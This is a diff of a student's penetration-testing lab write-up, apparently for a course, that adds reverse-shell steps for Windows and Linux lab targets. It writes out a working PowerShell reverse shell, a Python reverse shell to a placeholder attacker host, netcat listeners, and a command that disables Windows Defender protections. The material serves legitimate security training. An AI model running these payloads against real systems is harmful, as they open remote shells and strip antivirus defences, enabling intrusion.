@@ -93,9 +93,34 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.106',4
 ```
 Set-MpPreference -DisableIntrusionPreventionSystem $true -DisableIOAVProtection $true -DisableRealtimeMonitoring $true -DisableScriptScanning $true -EnableControlledFolderAccess Disabled -EnableNetworkProtection AuditMode -Force -MAPSReporting Disabled -SubmitSamplesConsent NeverSend
 ```
-
 ### Deliverable 3.  Access your windows system on SEC335-WAN via remmina (so that you can copy paste). Provide a screenshot similar to the one below that shows the unsuccessful execution of powershell via cmd.exe followed by the successful reverse shell after you figure out how to turn off Windows Defender.
+* In Win10 box, in command prompt, re-run the powershell script
+```
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.106',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
+* In kali, re-run nc command
+```
+// Terminal window 1
+nc -nlvp 4449
+whoami
+```
+<img width="896" alt="Deliverable 3" src="https://user-images.githubusercontent.com/60114072/200426118-cd6abb12-e348-403b-b27e-47d6814bb14b.png">
 
+### Deliverable 4.  Hit the internet, see if you can create a python2,3 or php reverse shell on any of the linux targets.  Provide a screenshot similar to the one below as well as the full text of the command used and the results of the id command invoked on the rocky through the reverse shell.
+* https://highon.coffee/blog/reverse-shell-cheat-sheet/
+```
+// Terminal Window 1
+ssh sarah.fornaldes@cyber@10.0.17.200
+```
+```
+// Terminal Window 2
+nc -nlvp 4449
+```
+```
+// Terminal Window 1
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKING-IP",80));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+```
 
+## Reflection:
 
-
+This lab was pretty easy, I had a bit of a problem getting the script for deliverable 3 to work though.
